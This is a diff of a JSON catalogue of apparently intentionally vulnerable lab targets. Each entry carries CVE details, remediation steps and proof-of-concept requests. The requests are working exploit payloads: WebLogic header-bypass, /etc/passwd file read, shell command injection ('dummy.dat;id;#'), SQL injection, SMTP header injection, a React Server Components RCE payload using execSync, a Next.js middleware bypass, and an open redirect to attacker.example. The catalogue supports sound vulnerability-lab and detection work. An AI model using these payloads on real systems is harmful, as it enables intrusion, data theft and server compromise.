-    "remedy": "Update the WPvivid Backup & Migration plugin to version 0.9.124 or later.\nAudit the server for any unauthorized PHP files in publicly accessible\ndirectories. Review server access logs for suspicious requests to the\nwpvivid_action=send_to_site endpoint.\n",
     "remediation": [
       "Upgrade WPvivid Backup & Migration plugin to version 0.9.124 or later",
       "Audit wp-content/uploads/ for unauthorized PHP files",
@@ -2309,8 +2368,7 @@
     },
     "providers": {
       "docker-compose": {
-        "path": "docker-compose.yaml",
-        "port": 8321
+        "path": "docker-compose.yaml"
       }
     },
     "post-install": [
@@ -2338,7 +2396,6 @@
       ],
       "type": "CVE",
       "cve": "CVE-2026-21962",
-      "cwe": "CWE-287",
       "cvss": {
         "score": 10.0,
         "severity": "critical"
@@ -2369,11 +2426,13 @@
     },
     "vulnerabilities": [
       {
-        "id": 1,
+        "id": "1",
         "name": "Full Headers Bypass",
+        "cwe": "CWE-287",
         "description": "Uses all three vulnerable headers with localhost IP and Base64 payload",
         "endpoint": "/bea_wls_internal/ProxyServlet",
         "method": "GET",
+        "auth_required": false,
         "headers": [
           {
             "name": "wl-proxy-client-ip",
@@ -2396,11 +2455,13 @@
         ]
       },
       {
-        "id": 2,
+        "id": "2",
         "name": "Direct ProxyServlet Access",
+        "cwe": "CWE-287",
         "description": "Direct access to ProxyServlet with injected headers (no path traversal)",
         "endpoint": "/bea_wls_internal/ProxyServlet",
         "method": "GET",
+        "auth_required": false,
         "headers": [
           {
             "name": "wl-proxy-client-ip",
@@ -2419,11 +2480,13 @@
         "response": "HTTP/1.1 200 OK\n\nProxy Servlet\nBEA WebLogic Server Proxy Servlet\nMode: VULNERABLE (CVE-2026-21962)\n"
       },
       {
-        "id": 3,
+        "id": "3",
         "name": "Single Header Bypass",
+        "cwe": "CWE-287",
         "description": "Bypass using only wl-proxy-client-ip header",
         "endpoint": "/bea_wls_internal/ProxyServlet",
         "method": "GET",
+        "auth_required": false,
         "headers": [
           {
             "name": "wl-proxy-client-ip",
@@ -2434,11 +2497,13 @@
         "response": "HTTP/1.1 200 OK\n\nProxy Servlet\nBEA WebLogic Server Proxy Servlet\n"
       },
       {
-        "id": 4,
+        "id": "4",
         "name": "Console Path Traversal",
+        "cwe": "CWE-287",
         "description": "Access via console path traversal",
         "endpoint": "/console/..;/bea_wls_internal/ProxyServlet",
         "method": "GET",
+        "auth_required": false,
         "headers": [
           {
             "name": "wl-proxy-client-ip",
@@ -2461,11 +2526,13 @@
         ]
       },
       {
-        "id": 5,
+        "id": "5",
         "name": "Different Payload - Reverse Shell Command",
+        "cwe": "CWE-287",
         "description": "Bypass with different Base64 encoded payload (id command)",
         "endpoint": "/bea_wls_internal/ProxyServlet",
         "method": "GET",
+        "auth_required": false,
         "headers": [
           {
             "name": "wl-proxy-client-ip",
@@ -2489,11 +2556,14 @@
         ]
       },
       {
-        "id": 6,
+        "id": "6",
         "name": "Normal Request - Should Fail",
+        "cwe": "CWE-287",
         "description": "Request without malicious headers (should return 401)",
         "endpoint": "/bea_wls_internal/ProxyServlet",
         "method": "GET",
+        "auth_required": false,
+        "vulnerable": false,
         "headers": [],
         "request": "GET /bea_wls_internal/ProxyServlet HTTP/1.1\nHost: {{Hostname}}\nUser-Agent: Mozilla/5.0\nAccept: */*\nConnection: close\n",
         "response": "HTTP/1.1 401 Unauthorized\nWWW-Authenticate: Basic realm=\"WebLogic Server\"\n\n401 Unauthorized\n401 Unauthorized\n",
@@ -2504,7 +2574,17 @@
     ],
     "technical": "The vulnerability exists in the WebLogic Server Proxy Plug-in's request handling mechanism.\nThe plug-in fails to adequately validate and sanitize incoming HTTP headers used for\nproxy functionality, specifically:\n\n- wl-proxy-client-ip\n- proxy-client-ip\n- x-forwarded-for\n\nAttackers can inject malicious payloads by:\n1. Using semicolon-delimited values instead of comma-delimited (bypassing IP validation)\n2. Appending Base64-encoded commands (Y21kOndob2FtaQ== decodes to \"cmd:whoami\")\n3. Path traversal sequences (..;) to access restricted internal endpoints like /bea_wls_internal/ProxyServlet\n\nThe ProxyServlet is an internal WebLogic component that should not be directly accessible\nfrom external sources. The authentication bypass allows attackers to route requests through\nthis servlet, potentially accessing backend administration interfaces and internal APIs.\n",
     "impact": "Critical impact due to CVSS 10.0 severity:\n\n- Unauthorized access to backend WebLogic Server resources\n- Complete authentication bypass on affected proxy configurations\n- Ability to create, modify, or delete critical data\n- Potential for full system compromise\n- Lateral movement into internal network segments\n- Access to administrative interfaces and sensitive configuration data\n\nThe vulnerability is particularly dangerous because:\n- It requires no authentication\n- It has low attack complexity\n- It can be exploited over standard HTTP/HTTPS\n- WebLogic is widely deployed in enterprise environments\n- The proxy plug-in sits between public internet and internal applications\n",
-    "remedy": "1. Apply Oracle's January 2026 Critical Patch Update immediately:\n   https://www.oracle.com/security-alerts/cpujan2026.html\n\n2. Temporary mitigations (until patching):\n   - Restrict network exposure of Oracle HTTP Server and WebLogic Proxy Plug-in\n   - Place behind WAF (Web Application Firewall) with appropriate rules\n   - Implement IP allowlisting for administrative access\n   - Monitor for suspicious requests containing injected headers\n   - Block access to /bea_wls_internal/ paths at the network perimeter\n\n3. Review and harden proxy configurations:\n   - Disable unused functional modules\n   - Follow principle of least privilege\n   - Do not expose services to internet unless necessary\n",
+    "remediation": [
+      "Apply Oracle's January 2026 Critical Patch Update immediately: https://www.oracle.com/security-alerts/cpujan2026.html",
+      "Until patching, restrict network exposure of Oracle HTTP Server and WebLogic Proxy Plug-in",
+      "Until patching, place the server behind a WAF (Web Application Firewall) with appropriate rules",
+      "Until patching, implement IP allowlisting for administrative access",
+      "Until patching, monitor for suspicious requests containing injected headers",
+      "Until patching, block access to /bea_wls_internal/ paths at the network perimeter",
+      "Review and harden proxy configurations: disable unused functional modules",
+      "Follow principle of least privilege",
+      "Do not expose services to internet unless necessary"
+    ],
     "poc": {
       "nuclei": [
         "vt-2026-21962.nuclei.yaml"
@@ -2512,11 +2592,7 @@
     },
     "providers": {
       "docker-compose": {
-        "path": "docker-compose.yaml",
-        "image": "ghcr.io/happyhackingspace/vt-2026-21962:latest",
-        "ports": [
-          8090
-        ]
+        "path": "docker-compose.yaml"
       }
     },
     "post-install": [
@@ -2538,7 +2614,6 @@
       ],
       "type": "CVE",
       "cve": "CVE-2025-24963",
-      "cwe": "CWE-22",
       "cvss": {
         "score": 9.8,
         "severity": "critical"
@@ -2551,22 +2626,33 @@
         "rce",
         "vitest",
         "api-exposure"
+      ],
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2025-24963",
+        "https://github.com/vitest-dev/vitest/security/advisories/GHSA-8gvc-j273-4wm5",
+        "https://github.com/projectdiscovery/nuclei-templates-labs/tree/main/http/cves/2025/CVE-2025-24963"
       ]
     },
-    "vulnerabilities": {
-      "endpoint": "/__screenshot-error",
-      "method": "GET",
-      "param": "file",
-      "request": "GET /__screenshot-error?file=/etc/passwd HTTP/1.1\nHost: {{target}}\n",
-      "response": "HTTP/1.1 200 OK\nContent-Type: image/png\n\nroot:x:0:0:root:/root:/bin/bash\n...\n"
-    },
+    "vulnerabilities": [
+      {
+        "id": "screenshot_error_lfi",
+        "name": "Arbitrary file read through /__screenshot-error",
+        "cwe": "CWE-22",
+        "endpoint": "/__screenshot-error",
+        "method": "GET",
+        "param": "file",
+        "location": "query",
+        "auth_required": false,
+        "request": "GET /__screenshot-error?file=/etc/passwd HTTP/1.1\nHost: {{target}}\n",
+        "response": "HTTP/1.1 200 OK\nContent-Type: image/png\n\nroot:x:0:0:root:/root:/bin/bash\n...\n"
+      }
+    ],
     "technical": "The `__screenshot-error` handler in `@vitest/browser` (middleware) allows unauthenticated file reading.\nThe server exposes this endpoint when `ui: true` is enabled in `vitest.config.ts`.\nIt does not validate the `file` parameter properly, allowing traversal or direct absolute path access.\n",
     "impact": "Attackers can read arbitrary files from the server (LFI), including source code, configuration files, and credentials.\nIn some configurations, interaction with the browser runner API may lead to Remote Code Execution (RCE).\n",
-    "remedy": "Upgrade to Vitest version 3.0.4 or later.\nRestrict Vitest to listen only on localhost (127.0.0.1).\nEnsure `ui: false` if external access is required for other reasons.\n",
-    "references": [
-      "https://nvd.nist.gov/vuln/detail/CVE-2025-24963",
-      "https://github.com/vitest-dev/vitest/security/advisories/GHSA-8gvc-j273-4wm5",
-      "https://github.com/projectdiscovery/nuclei-templates-labs/tree/main/http/cves/2025/CVE-2025-24963"
+    "remediation": [
+      "Upgrade to Vitest version 3.0.4 or later.",
+      "Restrict Vitest to listen only on localhost (127.0.0.1).",
+      "Ensure `ui: false` if external access is required for other reasons."
     ],
     "poc": {
       "nuclei": [
@@ -2575,8 +2661,7 @@
     },
     "providers": {
       "docker-compose": {
-        "path": "docker-compose.yaml",
-        "port": 63315
+        "path": "docker-compose.yaml"
       }
     },
     "category": "cves",
@@ -6143,7 +6228,6 @@
       ],
       "type": "CVE",
       "cve": "CVE-2026-25512",
-      "cwe": "CWE-78",
       "cvss": {
         "score": 9.4,
         "severity": "critical"
@@ -6173,21 +6257,22 @@
         "https://nvd.nist.gov/vuln/detail/CVE-2026-25512"
       ]
     },
-    "vulnerabilities": {
-      "endpoint": "/api/email/message/tnefAttachmentFromTempFile",
-      "method": "POST",
-      "param": "tmp_file",
-      "auth_required": true,
-      "request": "POST /api/email/message/tnefAttachmentFromTempFile HTTP/1.1\nHost: {{target}}\nContent-Type: application/x-www-form-urlencoded\nCookie: groupoffice={{session}}\nX-CSRFToken: {{csrf_token}}\n\ntmp_file=dummy.dat;{{payload}};%23\n",
-      "response": "HTTP/1.1 200 OK\n\n[Command output appears in response or written to file]\n"
-    },
+    "vulnerabilities": [
+      {
+        "id": "tnef_command_injection",
+        "name": "OS command injection through tmp_file",
+        "cwe": "CWE-78",
+        "endpoint": "/api/email/message/tnefAttachmentFromTempFile",
+        "method": "POST",
+        "param": "tmp_file",
+        "location": "body",
+        "auth_required": true,
+        "request": "POST /api/email/message/tnefAttachmentFromTempFile HTTP/1.1\nHost: {{target}}\nContent-Type: application/x-www-form-urlencoded\nCookie: groupoffice={{session}}\nX-CSRFToken: {{csrf_token}}\n\ntmp_file=dummy.dat;{{payload}};%23\n",
+        "response": "HTTP/1.1 200 OK\n\n[Command output appears in response or written to file]\n"
+      }
+    ],
     "technical": "The vulnerability exists in `www/modules/email/controller/MessageController.php` in the `actionTnefAttachmentFromTempFile()` function.\n\nUser input from `tmp_file` parameter is passed directly to system shell commands without sanitization. The parameter is concatenated directly into an `exec()` call:\n\n```php\nexec(GO::config()->cmd_tnef.' -C '.$tmpFolder->path().' '.$tmpFile->path(), $output, $retVar);\n```\n\nBy injecting shell metacharacters (e.g., `;`, `|`, `$()`) into the `tmp_file` parameter, an authenticated attacker can break out of the intended command and execute arbitrary system commands.\n\n**Example Payload:** `tmp_file=dummy.dat;id;#`\n",
-    "owasp": {
-      "category": "A03:2021",
-      "name": "Injection"
-    },
     "impact": "Attackers can execute arbitrary system commands, leading to complete server compromise.\n",
-    "remedy": "Use language-specific APIs instead of shell commands, or sanitize all inputs with escapeshellarg().\n",
     "remediation": [
       "Avoid calling OS commands from application code",
       "Use language-specific APIs instead of shell commands",
@@ -6204,8 +6289,7 @@
     },
     "providers": {
       "docker-compose": {
-        "path": "docker-compose.yaml",
-        "port": 8080
+        "path": "docker-compose.yaml"
       }
     },
     "post-install": [
@@ -6235,7 +6319,6 @@
       ],
       "type": "CVE",
       "cve": "CVE-2026-23829",
-      "cwe": "CWE-150",
       "cvss": {
         "score": 5.3,
         "severity": "medium"
@@ -6261,15 +6344,21 @@
         "https://vulnerabletarget.com/VT-2026-23829"
       ]
     },
-    "vulnerabilities": {
-      "endpoint": "SMTP",
-      "method": "MAIL FROM / RCPT TO",
-      "request": "EHLO example.com\nMAIL FROM:<attacker@example.com>\nRCPT TO:<victim\\rX-Injected:true@example.com>\nDATA\n...\n",
-      "response": "250 Ok\n(Header injected in received email)\n"
-    },
+    "vulnerabilities": [
+      {
+        "id": "smtp_header_injection",
+        "name": "SMTP header injection through RCPT TO and MAIL FROM",
+        "cwe": "CWE-150",
+        "auth_required": false,
+        "request": "EHLO example.com\nMAIL FROM:<attacker@example.com>\nRCPT TO:<victim\\rX-Injected:true@example.com>\nDATA\n...\n",
+        "response": "250 Ok\n(Header injected in received email)\n"
+      }
+    ],
     "technical": "SMTP Header Injection via insufficient regex in address validation.\nFile: internal/smtp/session.go\n\nThe regex pattern used to validate MAIL FROM and RCPT TO addresses:\n  var (\n    addressRegex = regexp.MustCompile(`[^\\x00-\\x1f]+`)  // Flawed regex\n  )\n\nThe regex fails to properly exclude carriage return (\\r, 0x0D) and\nline feed (\\n, 0x0A) characters when used inside a negated character class.\nThis allows an attacker to inject arbitrary SMTP headers by including\nbare CR characters in the email address.\n\nPayload: MAIL FROM:<attacker\\rX-Pwned:injected>\nThe \\r (0x0D) breaks out of the address and injects a new header line.\n",
     "impact": "Attackers can inject arbitrary SMTP headers into emails processed by Mailpit.\nThis could lead to:\n- Email spoofing and phishing attacks\n- Bypassing spam filters\n- Corrupting email metadata\n- Potential email routing manipulation\n",
-    "remedy": "Update Mailpit to version 1.28.3 or later.\nThe fix properly validates email addresses using RFC-compliant parsing\ninstead of a flawed regex pattern.\n",
+    "remediation": [
+      "Update Mailpit to version 1.28.3 or later. The fix properly validates email addresses using RFC-compliant parsing instead of a flawed regex pattern."
+    ],
     "poc": {
       "nuclei": [
         "vt-2026-23829-inject.yaml",
@@ -6279,11 +6368,7 @@
     },
     "providers": {
       "docker-compose": {
-        "path": "docker-compose.yaml",
-        "ports": [
-          1025,
-          8025
-        ]
+        "path": "docker-compose.yaml"
       }
     },
     "post-install": [
@@ -6308,7 +6393,6 @@
       ],
       "type": "CVE",
       "cve": "CVE-2026-1207",
-      "cwe": "CWE-89",
       "cvss": {
         "score": 8.1,
         "severity": "high"
@@ -6323,23 +6407,33 @@
         "django",
         "postgis",
         "injection"
+      ],
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-1207",
+        "https://www.djangoproject.com/weblog/2026/feb/04/security-releases/",
+        "https://github.com/django/django/security/advisories",
+        "https://vulnerabletarget.com/VT-2026-1207"
       ]
     },
-    "vulnerabilities": {
-      "endpoint": "/",
-      "method": "GET",
-      "param": "band",
-      "request": "GET /?band=1)%20AND%201=CAST((SELECT%20version())%20AS%20INT)%20-- HTTP/1.1\nHost: {{target}}\n",
-      "response": "HTTP/1.1 500 Internal Server Error\n\nError: invalid input syntax for type integer: \"PostgreSQL 15.4 ...\"\n"
-    },
+    "vulnerabilities": [
+      {
+        "id": "band_sqli",
+        "name": "SQL injection through the band parameter",
+        "cwe": "CWE-89",
+        "endpoint": "/",
+        "method": "GET",
+        "param": "band",
+        "location": "query",
+        "auth_required": false,
+        "request": "GET /?band=1)%20AND%201=CAST((SELECT%20version())%20AS%20INT)%20-- HTTP/1.1\nHost: {{target}}\n",
+        "response": "HTTP/1.1 500 Internal Server Error\n\nError: invalid input syntax for type integer: \"PostgreSQL 15.4 ...\"\n"
+      }
+    ],
     "technical": "SQL Injection in PostGISOperator.check_raster method.\nFile: django/contrib/gis/db/backends/postgis/operations.py\n\nThe band_lhs/band_rhs parameters are concatenated directly into SQL via\nstring formatting (%s) instead of parameterized queries:\n  template_params[\"rhs\"] = \"%s, %s\" % (template_params[\"rhs\"], lookup.band_rhs)\n\nPayload: 1) AND 1=CAST((SELECT version()) AS INT) --\nThis closes the ST_Intersects function and injects arbitrary SQL.\n",
     "impact": "Attackers can execute arbitrary SQL commands on the PostGIS database,\npotentially leading to data extraction, modification, or deletion.\n",
-    "remedy": "Update Django to version 6.0.2, 5.2.11, or 4.2.28.\nAlternatively, validate band index parameter to ensure it's an integer.\n",
-    "references": [
-      "https://nvd.nist.gov/vuln/detail/CVE-2026-1207",
-      "https://www.djangoproject.com/weblog/2026/feb/04/security-releases/",
-      "https://github.com/django/django/security/advisories",
-      "https://vulnerabletarget.com/VT-2026-1207"
+    "remediation": [
+      "Update Django to version 6.0.2, 5.2.11, or 4.2.28.",
+      "Alternatively, validate band index parameter to ensure it's an integer."
     ],
     "poc": {
       "nuclei": [
@@ -6351,8 +6445,7 @@
     },
     "providers": {
       "docker-compose": {
-        "path": "docker-compose.yaml",
-        "port": 8000
+        "path": "docker-compose.yaml"
       }
     },
     "category": "cves",
@@ -6382,6 +6475,23 @@
         "https://vulnerabletarget.com/VT-2025-64459"
       ]
     },
+    "vulnerabilities": [
+      {
+        "id": "connector_injection",
+        "name": "Query logic injection through the _connector parameter",
+        "cwe": "CWE-89",
+        "endpoint": "/search/",
+        "method": "GET",
+        "param": "_connector",
+        "location": "query",
+        "auth_required": false,
+        "description": "The search view passes all query parameters to QuerySet.filter(). The\n_connector parameter is an internal argument of Django and changes how the\nconditions are joined. A normal search for the private record returns no\nresult. The same search with _connector returns it.\n",
+        "request": "GET /search/?_connector=OR%201=1%20OR&title__icontains=Area%2051%20Plans&status=private HTTP/1.1\nHost: {{Hostname}}\n",
+        "response": "HTTP/1.1 200 OK\nContent-Type: text/html; charset=utf-8\n\nArea 51 Plans\nprivate\nTop secret plans. Do not distribute.\n"
+      }
+    ],
+    "technical": "The view in vt202564459/views.py expands the request parameters into the filter:\n\nSecretData.objects.filter(status='public', **params)\n\nDjango builds a Q object from these arguments. Q also takes the internal argument _connector, and affected versions do not check its value. The value goes into the SQL text between the conditions, so \"OR 1=1 OR\" makes the WHERE clause true for every row.\n",
+    "impact": "An attacker without an account removes the status='public' condition and reads the private records. The value of _connector becomes part of the SQL query, so the attacker controls the logic of the query.\n",
     "poc": {
       "nuclei": [
         "vt-2025-64459.nuclei.yaml"
@@ -6417,7 +6527,6 @@
       ],
       "fixed_version": "React 19.2.1, Next.js 15.0.4",
       "cve": "CVE-2025-55182",
-      "cwe": "CWE-502",
       "cvss": {
         "score": "10.0",
         "metrics": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H"
@@ -6427,23 +6536,29 @@
         "deserialization",
         "react",
         "nextjs"
+      ],
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2025-55182",
+        "https://github.com/vercel/next.js/security/advisories/GHSA-9qr9-h5gf-34mp",
+        "https://github.com/assetnote/react2shell-scanner",
+        "https://github.com/l4rm4nd/CVE-2025-55182"
       ]
     },
-    "vulnerabilities": {
-      "endpoint": "/",
-      "method": "POST",
-      "param": "multipart/form-data",
-      "request": "POST / HTTP/1.1\nNext-Action: x\nContent-Type: multipart/form-data; boundary=----WebKitFormBoundary\n\n------WebKitFormBoundary\nContent-Disposition: form-data; name=\"0\"\n\n{\"then\":\"$1:__proto__:then\",\"status\":\"resolved_model\",\"reason\":-1,\"value\":\"{\\\"then\\\":\\\"$B1337\\\"}\",\"_response\":{\"_prefix\":\"var res=process.mainModule.require('child_process').execSync('id').toString().trim();;throw Object.assign(new Error('NEXT_REDIRECT'),{digest:res});\",\"_chunks\":\"$Q2\",\"_formData\":{\"get\":\"$1:constructor:constructor\"}}}\n...\n"
-    },
+    "vulnerabilities": [
+      {
+        "id": "server_action_deserialization",
+        "name": "Unsafe deserialization of a Server Action request",
+        "cwe": "CWE-502",
+        "endpoint": "/",
+        "method": "POST",
+        "param": "0",
+        "location": "body",
+        "auth_required": false,
+        "request": "POST / HTTP/1.1\nNext-Action: x\nContent-Type: multipart/form-data; boundary=----WebKitFormBoundary\n\n------WebKitFormBoundary\nContent-Disposition: form-data; name=\"0\"\n\n{\"then\":\"$1:__proto__:then\",\"status\":\"resolved_model\",\"reason\":-1,\"value\":\"{\\\"then\\\":\\\"$B1337\\\"}\",\"_response\":{\"_prefix\":\"var res=process.mainModule.require('child_process').execSync('id').toString().trim();;throw Object.assign(new Error('NEXT_REDIRECT'),{digest:res});\",\"_chunks\":\"$Q2\",\"_formData\":{\"get\":\"$1:constructor:constructor\"}}}\n...\n"
+      }
+    ],
     "technical": "Pre-authentication Remote Code Execution in React Server Components (RSC).\nExploits unsafe deserialization in Server Action response processing.\nAn attacker can pollute the object prototype and trigger arbitrary Node.js code\nexecution via the `_prefix` property in the RSC stream.\n",
     "impact": "Total system compromise. An unauthenticated attacker can execute arbitrary\nsystem commands on the server with the privileges of the application process.\n",
-    "remedy": "Upgrade React to version 19.2.1 or higher.\nUpgrade Next.js to version 15.0.4 or higher.\n",
-    "references": [
-      "https://nvd.nist.gov/vuln/detail/CVE-2025-55182",
-      "https://github.com/vercel/next.js/security/advisories/GHSA-9qr9-h5gf-34mp",
-      "https://github.com/assetnote/react2shell-scanner",
-      "https://github.com/l4rm4nd/CVE-2025-55182"
-    ],
     "poc": {
       "nuclei": [
         "vt-2025-55182.nuclei.yaml"
@@ -6476,7 +6591,6 @@
       ],
       "fixed_version": "15.2.3",
       "cve": "CVE-2025-29927",
-      "cwe": "CWE-287",
       "cvss": {
         "score": "9.1",
         "metrics": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N"
@@ -6485,15 +6599,32 @@
         "nextjs",
         "middleware",
         "auth-bypass"
+      ],
+      "references": [
+        "https://zhero-web-sec.github.io/research-and-things/nextjs-and-the-corrupt-middleware",
+        "https://github.com/vercel/next.js/security/advisories/GHSA-f82v-jwr5-mffw",
+        "https://slcyber.io/assetnote-security-research-center/doing-the-due-diligence-analysing-the-next-js-middleware-bypass-cve-2025-29927/",
+        "https://github.com/projectdiscovery/nuclei-templates-labs/tree/main/http/cves/2025/CVE-2025-29927",
+        "https://vulnerabletarget.com/VT-2025-29927"
       ]
     },
-    "references": [
-      "https://zhero-web-sec.github.io/research-and-things/nextjs-and-the-corrupt-middleware",
-      "https://github.com/vercel/next.js/security/advisories/GHSA-f82v-jwr5-mffw",
-      "https://slcyber.io/assetnote-security-research-center/doing-the-due-diligence-analysing-the-next-js-middleware-bypass-cve-2025-29927/",
-      "https://github.com/projectdiscovery/nuclei-templates-labs/tree/main/http/cves/2025/CVE-2025-29927",
-      "https://vulnerabletarget.com/VT-2025-29927"
+    "vulnerabilities": [
+      {
+        "id": "middleware_bypass",
+        "name": "Middleware bypass through the x-middleware-subrequest header",
+        "cwe": "CWE-287",
+        "endpoint": "/api/secret",
+        "method": "GET",
+        "param": "x-middleware-subrequest",
+        "location": "header",
+        "auth_required": false,
+        "description": "The middleware of the lab protects /dashboard, /admin, /profile and\n/api/secret. Without the header, a request to these paths is redirected to\n/unauthorized. With the header, Next.js skips the middleware and serves the\nprotected page.\n",
+        "request": "GET /api/secret HTTP/1.1\nHost: {{Hostname}}\nx-middleware-subrequest: middleware\n",
+        "response": "HTTP/1.1 200 OK\n\n{\"message\":\"This is a protected API endpoint\",\"data\":\"secret-data-123\",\"vulnerabilityStatus\":\"CONFIRMED: Middleware bypass successful\"}\n"
+      }
     ],
+    "technical": "Next.js uses the internal header x-middleware-subrequest to stop a middleware that calls itself. The server accepts this header from any client. When the value names the middleware file, Next.js treats the request as an internal one and does not run the middleware.\n\nThe lab runs Next.js 14.0.0 with middleware.js in the root of the project, so the value is \"middleware\". A project that keeps the file in src/ needs \"src/middleware\".\n",
+    "impact": "An attacker without an account reaches every page and API route that only the middleware protects. If the application checks authorization in the middleware, this check does not run.\n",
     "poc": {
       "nuclei": [
         "vt-2025-29927.nuclei.yaml"
@@ -6530,7 +6661,6 @@
       ],
       "fixed_version": "latest",
       "cve": "CVE-2024-53995",
-      "cwe": "CWE-601",
       "cvss": {
         "score": "1.9",
         "metrics": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:L/A:N"
@@ -6548,6 +6678,23 @@
         "https://vulnerabletarget.com/VT-2024-53995"
       ]
     },
+    "vulnerabilities": [
+      {
+        "id": "login_open_redirect",
+        "name": "Open redirect through the next parameter of /login/",
+        "cwe": "CWE-601",
+        "endpoint": "/login/",
+        "method": "POST",
+        "param": "next",
+        "location": "query",
+        "auth_required": false,
+        "description": "POST /login/ redirects to the next query parameter without a check of the\naddress. The redirect also happens when the login fails, so the attacker\nneeds no account.\n",
+        "request": "POST /login/?next=https://attacker.example HTTP/1.1\nHost: {{Hostname}}\nContent-Length: 0\n",
+        "response": "HTTP/1.1 302 Found\nServer: TornadoServer/6.4\nLocation: https://attacker.example\n"
+      }
+    ],
+    "technical": "LoginHandler in sickchill/views/authentication.py reads the next query argument and passes it to self.redirect():\n\nnext_ = self.get_query_argument(\"next\", next_)\nself.redirect(next_ or \"/\" + settings.DEFAULT_PAGE + \"/\")\n\nThe code does not check that the address stays on the same host. post() reaches this line after a failed login too. get() has the same redirect for a user who is already logged in.\n",
+    "impact": "An attacker sends a link that starts with the address of a trusted SickChill server. After the login form the browser goes to a site that the attacker controls, for example a copy of the login page that collects the password.\n",
     "poc": {
       "nuclei": [
         "vt-2024-53995.nuclei.yaml"
